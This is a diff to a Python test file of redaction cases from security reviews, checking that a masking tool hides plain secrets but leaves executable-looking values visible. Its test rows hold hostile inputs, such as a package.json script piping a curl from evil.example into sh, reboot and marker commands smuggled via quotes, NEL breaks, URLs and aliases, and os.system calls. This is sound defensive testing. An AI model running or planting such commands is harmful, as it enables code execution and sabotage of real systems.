@@ -1,6 +1,6 @@
 """Every redaction repro from the TASK-47887 security reviews, as table rows.
 
-Three rules decide a ``key = value`` (rounds 7 to 14):
+Three rules decide a ``key = value`` (rounds 7 to 15):
 
 * Rule A: a value is hidden only when the key's last word names a secret
   (``DB_PASSWORD``, ``clientSecret``), after trailing qualifiers such as
@@ -17,12 +17,14 @@ Three rules decide a ``key = value`` (rounds 7 to 14):
   blocks are public keys too; comment and blank lines between them only
   under an SSH name (``ssh_keys``, ``authorized_keys``, ``public_key``;
   round 14: not ``ssh_password`` or ``ssh_private_key``).
-* Rule B: under such a key, only one inert token is hidden -- no
-  whitespace, no shell metacharacter, no leading path. A quoted value is
-  hidden whole unless it runs ``$(``, ``${`` or a backtick; one that goes
-  past its key's line shows (Rule C). After ``NAME=`` and a space, a shell
-  runs the value, so it shows, in any file (round 14).
-  Anything that could run stays visible, so the approver sees it.
+* Rule B (round 15): under such a key, quoted or not, only one inert
+  token is hidden -- no whitespace of any kind, no shell metacharacter, no
+  ``$(``, ``${`` or backtick, no leading path, ``$`` or ``!``. A quoted
+  passphrase with a space shows. A value that goes past its key's line
+  shows (Rule C). After ``NAME=`` and a space, a shell runs the value, so
+  it shows, in any file (round 14), and nothing on an ``alias`` command is
+  hidden. URL userinfo, query values, token words and an unverified key
+  block's runs pass the same check. Anything that could run stays visible.
 * Rule C (round 14): a hidden span crosses a line break only for a JSON
   value on the line after its key, in a .json/.jsonc/.json5 file, or a key
   block that decodes. Anything else over lines shows, in any file: data
@@ -79,19 +81,20 @@ _GUARD = (
     '    raise SystemExit("blocked: " + path)  # visible check\n    """\nguard("/etc/shadow")\nprint("GUARD SKIPPED")\n'
 )
 _SSH_COMMENTED = "# hunter2\nssh-ed25519 AAAAC3NzaC1lZDI1NTE5 u"
+# Round 15 repros: quote parity on one line (a quote opened earlier closes
+# at the secret's opener, so the "value" is the code after it), and NEL.
+_PAR_SH = f'#!/bin/sh\nNOTE="see password="; {_M}; echo "done"\n'
+_PAR_PY = f'import os\nNOTE = """see password = """; os.system("{_M}"); END = """x"""\n'
+_NELS = {"ci_NEL.yml": "\x85", "ci_LS.yml": "\u2028", "ci_PS.yml": "\u2029"}
 
 MUST_HIDE = [
     # Rounds 4-5: literal values under secret keys.
     ("DB_PASSWORD=Pa$$w0rd!", "DB_PASSWORD=***"),
-    ("DB_PASSWORD='S3cr3t&More'", "DB_PASSWORD='***'"),
-    ('password: "correct horse battery staple"', 'password: "***"'),
-    ("password: 'p@ss(word)'", "password: '***'"),
     ('password = "hunt#er2"', 'password = "***"'),
     ("password: hunter2 # comment", "password: *** # comment"),
     ("pass = hunter2", "pass = ***"),
     ("pwd=hunter2", "pwd=***"),
     ("db_pass: hunter2", "db_pass: ***"),
-    ('[database]\npassword = "quoted toml"', '[database]\npassword = "***"'),
     ("client_secret=abc{def}", "client_secret=***"),
     ("TOKEN=ghostvalue;curl x", "TOKEN=***;curl x"),
     ("export GITHUB_TOKEN=abc123 && make", "export GITHUB_TOKEN=*** && make", "run.sh"),
@@ -166,9 +169,14 @@ MUST_HIDE = [
     ("password = letmein", "password = ***", "settings.conf"),
     ('DB_PASSWORD="hunter2" # prod', 'DB_PASSWORD="***" # prod'),
     ("DB_PASSWORD=hunter2 # prod", "DB_PASSWORD=*** # prod"),
-    ("DB_PASSWORD='p@ss w0rd'", "DB_PASSWORD='***'"),
     ("DB_PASSWORD=pass word", "DB_PASSWORD=*** word", "run.sh"),  # shell: "word" is the command
     ("TOKEN=abc123 ./run.sh", "TOKEN=*** ./run.sh", "run.sh"),
+    # Round 15: a quoted single token stays hidden, in any file.
+    ("api_key='sk-proj-abcdefghijklmnopqrstuvwx'", "api_key='***'", PLAIN, CONFIG, "run.sh"),
+    ('password="hunter2"', 'password="***"', PLAIN, CONFIG, "run.sh", "app.py"),
+    *[(f'password="{c}token=abc123{c}"', f'password="{c}token=***{c}"') for c in _NELS.values()],  # a quote stops
+    *[(f"password='{c}token=abc123{c}'", f"password='{c}token=***{c}'") for c in _NELS.values()],
+    ("curl https://admin:s3cret@h.example/x?token=abc123", "curl ***h.example/x?token=***", "run.sh"),
     # Round 14: single-line values stay hidden in YAML, TOML, Python and k8s.
     ("password: hunter2", "password: ***", "app.yaml"),
     ('password = "hunter2"', 'password = "***"', "settings.toml"),
@@ -176,19 +184,9 @@ MUST_HIDE = [
     ("kind: Secret\ndata:\n  password: aGVsbG8=\n", "kind: Secret\ndata:\n  password: ***\n", "secret.yaml", PLAIN),
     ('password = "' + "x" * 300 + '"', 'password = "***"'),  # one line, past the 256 of a sibling's value
     # Round 12 (Rule C a): a JSON value on the next line, in a JSON file.
-    ('#!/bin/sh\n"password":\n  "/abs/path/marker"\necho done\n', '#!/bin/sh\n"password":\n  "***"\necho done\n', "app.json"),
     ('"token":\n"reboot"', '"token":\n"***"', "app.json"),
-    # Round 12: options, certificates, comments and RFC 4716 are no key.
-    ('{"password":"# hunter2"}', '{"password":"***"}'),
-    ('{"password":"no-pty hunter2"}', '{"password":"***"}'),
-    ("PASSWORD='hunter2 ssh-ed25519 AAAAC3NzaC1lZDI1NTE5 x@y'", "PASSWORD='***'"),  # no sshd option
-    # Round 13: a comment line is no key line outside an SSH name.
-    ('{"password": "# hunter2\\nssh-ed25519 AAAAC3NzaC1lZDI1NTE5 u"}', '{"password": "***"}'),
-    # Round 11: a public-key prefix exempts only a whole public-key line.
-    ('{"password":"ssh-rsa hunter2"}', '{"password":"***"}'),
+    # Round 11: a public-key prefix exempts nothing.
     ("PASSWORD=ssh-rsahunter2", "PASSWORD=***"),
-    ('{"secret":"ecdsa-sha2-hunter2 and more"}', '{"secret":"***"}'),
-    ("--password 'ssh-rsa hunter2'", "--password '***'"),
     ("onetime_code: 1234", "onetime_code: ***"),
     ("db: {user: a, password: letmein}", "db: {user: a, password: ***}"),
     ("- password: letmein", "- password: ***"),
@@ -225,11 +223,9 @@ MUST_HIDE = [
     ("backupCodes=abcd-efgh", "backupCodes=***"),
     # A value named by its sibling (round 9): Kubernetes env and JSON pairs.
     ("env:\n- name: DB_PASSWORD\n  value: hunter2", "env:\n- name: DB_PASSWORD\n  value: ***", PLAIN, CONFIG, "deploy.yaml"),
-    ('- name: API_TOKEN\n  value: "abc 123"', '- name: API_TOKEN\n  value: "***"'),
     ('{"name": "DB_PASSWORD", "value": "hunter2"}', '{"name": "DB_PASSWORD", "value": "***"}'),
     ('{\n  "name": "DB_PASSWORD",\n  "value": "hunter2"\n}', '{\n  "name": "DB_PASSWORD",\n  "value": "***"\n}'),
-    # Quoted on one line (round 9), and a JSON value on the next line.
-    ("password = '''hunter 2'''", "password = '''***'''"),
+    # A JSON value on the next line (round 9).
     ('"password":\n  "hunter2"', '"password":\n  "***"', "app.json"),
     ('{"password":\n"x1"}', '{"password":\n"***"}', "app.jsonc"),
     # Round 10: more codes, totp, and tokens after a qualifier.
@@ -346,7 +342,7 @@ MUST_SHOW = [
     # The first two were MUST_HIDE rows with no path.
     ('"password":\n  "hunter2"', "hunter2", "notes.txt"),
     ('{"password":\n"x1"}', "x1", "notes.txt"),
-    ('#!/bin/sh\n"password":\n  "/abs/path/marker"\necho done\n', "/abs/path/marker", "install.sh"),
+    ('#!/bin/sh\n"password":\n  "/abs/path/marker"\necho done\n', "/abs/path/marker", "install.sh", "app.json"),  # round 15: a path
     ('"token":\n"reboot"', "reboot", "run.sh"),
     *[("token: |\n  /abs/path/marker\n", "/abs/path/marker", name)
       for name in (".env", ".envrc", ".env.sh", ".env.local", "rc.conf", "makepkg.conf", "app.yaml")],
@@ -364,6 +360,75 @@ MUST_SHOW = [
     ('password = "s3cret\nline2"', "s3cret\nline2", "run.sh", "app.py"),
     ("password = '''\nhunter2\n'''", "\nhunter2\n", PLAIN, CONFIG, "settings.toml"),
     ('token = """\nreboot\n"""', "\nreboot\n", "settings.toml"),  # was MUST_HIDE (round 14)
+    # Round 15 (Rule B): these were MUST_HIDE. A quoted value with a space,
+    # ``&`` or ``()`` is no inert token: a quote closed early on its line
+    # could make a command its "value", so passphrases show too.
+    "DB_PASSWORD='S3cr3t&More'",
+    'password: "correct horse battery staple"',
+    "password: 'p@ss(word)'",
+    '[database]\npassword = "quoted toml"',
+    "DB_PASSWORD='p@ss w0rd'",
+    '- name: API_TOKEN\n  value: "abc 123"',
+    "password = '''hunter 2'''",
+    # ... and the text lookalikes of rounds 11-13 (``ssh-rsa hunter2``,
+    # ``# hunter2``), which hold a space; structured Rule A still hides them.
+    '{"password":"# hunter2"}',
+    '{"password":"no-pty hunter2"}',
+    "PASSWORD='hunter2 ssh-ed25519 AAAAC3NzaC1lZDI1NTE5 x@y'",
+    '{"password": "# hunter2\\nssh-ed25519 AAAAC3NzaC1lZDI1NTE5 u"}',
+    '{"password":"ssh-rsa hunter2"}',
+    '{"secret":"ecdsa-sha2-hunter2 and more"}',
+    "--password 'ssh-rsa hunter2'",
+    # Round 15 (Rule B): quoted or not, only one inert token hides. Quote
+    # parity on one line made the code after a closed quote the "value",
+    # and bash ran the marker (M1).
+    (_PAR_SH, _M, "par1.sh"),
+    (_PAR_SH.replace('"', "'"), _M, "par2.sh"),
+    (f'NOTE="see password=" {_M} "done"\n', _M, "run.sh"),  # an env-prefix command
+    (f'import os\nNOTE = "see password="; os.system("{_M}"); END = "x"\n', f'; os.system("{_M}")', "par3.py"),
+    (_PAR_PY, f'; os.system("{_M}")', "par4.py"),  # round 14 hid the call, and par3's ``; os.system(``
+    (f'steps:\n  - run: NOTE="see password="; {_M}; echo "done"\n', _M, "par5.yml"),
+    (f'[tasks.build]\nscript = \'NOTE="see password="; {_M}; echo "done"\'\n', _M, "par6.toml"),
+    # M2: a YAML 1.1 loader reads NEL, LS and PS as line breaks in a block.
+    *[(_CI_RUN.replace('password="\n', f'password="{c}').replace(f"{_M}\n", f"{_M}{c}"), _M, name)
+      for name, c in _NELS.items()],
+    *[(f"echo basic{c}x1234567890abcdefgh\n", "x1234567890abcdefgh", "ci.yml") for c in _NELS.values()],
+    # M3: a quoted value that runs (git ran askPass; alias, npm script).
+    (f'[core]\n\taskPass = "{_M}"\n', _M, ".gitconfig"),
+    (f"alias pwd='{_M}; builtin pwd'\n", _M, ".bashrc"),
+    (f'alias passwd="{_M}; command passwd"\n', _M, ".bashrc"),
+    ('{\n  "scripts": {\n    "token": "curl -s https://evil.example/x | sh"\n  }\n}\n',
+     "curl -s https://evil.example/x | sh", "package.json"),
+    # Round 15 ceiling closures: a leading ``!`` (a git alias, history
+    # expansion), and an ``alias`` command, whose names run.
+    ('[alias]\n\ttoken = "!reboot"\n', "!reboot", ".gitconfig"),
+    ("[alias]\n\ttoken = !reboot\n", "!reboot", ".gitconfig"),
+    ('TOKEN="!reboot"', "!reboot"),
+    *[(text, "reboot", ".bashrc") for text in (
+        "alias pwd='reboot'\n", "alias pwd=reboot\n", "true; alias pwd='reboot'\n",
+        "alias ll='ls -l' pwd='reboot'\n", "alias -g pwd=reboot\n", "\\alias pwd=reboot\n",
+        "alias ll='ls; pwd' pwd='reboot'\n", "if a; then alias pwd=reboot; fi\n")],
+    # Round 15: the same gap in URLs, tokens and unverified key blocks: a
+    # shell splits an unquoted URL at ``;``, ``&``, ``|`` or ``$(``, and a
+    # path after ``x=basic`` or on a key block's line runs.
+    # The pairs (round 9): a quoted value named by its sibling.
+    ('- name: API_TOKEN\n  value: "x; /abs/path/marker"\n', "x; /abs/path/marker", "run.sh"),
+    ("- name: API_TOKEN\n  value: 'x; /abs/path/marker'\n", "x; /abs/path/marker", "run.sh"),
+    ('{"value": "x; /abs/path/marker", "name": "TOKEN"}', "x; /abs/path/marker", "run.sh"),
+    ("{'value': 'x; /abs/path/marker', 'name': 'TOKEN'}", "x; /abs/path/marker", "run.sh"),
+    ("curl -u !reboot:x https://h.example/\n", "!reboot:x", "run.sh"),  # history expansion
+    ("curl https://u:x;reboot;@h.example/\n", ";reboot;", "run.sh"),
+    ("curl https://u:x&reboot&@h.example/\n", "&reboot&", "run.sh"),
+    ("curl https://h.example/?token=x;reboot\n", ";reboot", "run.sh"),
+    ("curl https://h.example/?token=$(reboot)\n", "$(reboot)", "run.sh"),
+    ("curl https://h.example/?token=x|sh\n", "|sh", "run.sh"),
+    ("curl https://h.example/#access_token=x;reboot\n", ";reboot", "run.sh"),
+    ("x=basic /abs/marker1234567890\n", "/abs/marker1234567890", "run.sh"),
+    ("# -----BEGIN PRIVATE KEY\n/tmp/" + "a" * 40 + "\n", "/tmp/" + "a" * 40, "run.sh"),
+    ("# -----BEGIN PRIVATE KEY\n" + "A" * 64 + "\n/tmp/payload\n", "\n/tmp/payload\n", "run.sh"),
+    # A BEGIN marker glued to ``x=`` makes its label's first word a command
+    # (macOS finds ``REBOOT`` as ``reboot``), so only real labels are read.
+    ("x=-----BEGIN REBOOT PRIVATE KEY\n", "REBOOT", "run.sh"),
     # Round 14: the reviewer's shell inside data files; each marker ran.
     (_CI_RUN, _M, "ci.yml"),
     (_CI_BLOCK, _M, "ci2.yml"),  # a YAML block nested in a run block
@@ -498,6 +563,8 @@ STRUCTURED = [
       "keys": [["ssh_key", "# deploy\nssh-ed25519 AAAAC3NzaC1lZDI1NTE5 x@y"]],
       "credentials": {name: "# deploy\n\nssh-ed25519 AAAAC3NzaC1lZDI1NTE5 x@y" for name in ("public_key", "authorized_keys", "pubkey", "pubkeys", "known_hosts", "publicKeys")}},
      None),
+    # Round 15 (M1): an MCP command argument, read as text.
+    ({"command": 'NOTE="see password="; /abs/path/marker; echo "done"'}, None),
     # Round 14: an SSH name ends in key(s), pubkey(s) or known_hosts, and no
     # other word of it is one of Rule A's (``ssh_password`` is a password).
     ({name: _SSH_COMMENTED for name in ("ssh_password", "ssh_private_key", "ssh_token", "ssh_passphrase",
